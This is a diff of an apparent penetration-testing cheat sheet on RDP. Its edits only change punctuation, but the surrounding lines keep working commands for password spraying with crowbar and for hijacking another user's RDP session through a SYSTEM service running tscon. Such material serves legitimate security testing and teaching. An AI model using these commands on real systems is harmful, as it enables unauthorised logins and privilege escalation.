@@ -24,7 +24,7 @@ You have a working credential (or NT hash) for a user who can log in over Remote
 
 ## Spray a login
 
-No credential yet but 3389 is open? Spray one password across a user list — mind the lockout policy. `crowbar` is purpose-built for RDP/VNC/SSH; `hydra` works too but keep the task count low (RDP dislikes parallel connections):
+No credential yet but 3389 is open? Spray one password across a user list: mind the lockout policy. `crowbar` is purpose-built for RDP/VNC/SSH; `hydra` works too but keep the task count low (RDP dislikes parallel connections):
 
 ```bash
 crowbar -b rdp -s TARGET/32 -U users.txt -c 'Password123!'        # RDP-SUCCESS lines are hits
@@ -55,7 +55,7 @@ Inside the session the folder appears under `\\tsclient\loot`.
 
 ## Session hijack (no password)
 
-On a host where you already have local admin, you can take over another user's disconnected (or live) RDP session without their password — impersonating them, which may hand you a Domain Admin. It needs `SYSTEM`: a service runs as `LocalSystem`, so create one whose binary is the `tscon` that attaches their session (ID from `query user`) to yours:
+On a host where you already have local admin, you can take over another user's disconnected (or live) RDP session without their password: impersonating them, which may hand you a Domain Admin. It needs `SYSTEM`: a service runs as `LocalSystem`, so create one whose binary is the `tscon` that attaches their session (ID from `query user`) to yours:
 
 ```cmd
 query user
@@ -63,7 +63,7 @@ sc.exe create sessionhijack binpath= "cmd.exe /k tscon 2 /dest:rdp-tcp#13"
 net start sessionhijack
 ```
 
-`2` is the target's session ID, `rdp-tcp#13` is your own session name — both from `query user`. A new console opens as that user. (Patched on Server 2019 and later; works on older Windows.)
+`2` is the target's session ID, `rdp-tcp#13` is your own session name, both from `query user`. A new console opens as that user. (Patched on Server 2019 and later; works on older Windows.)
 
 ## Notes
 
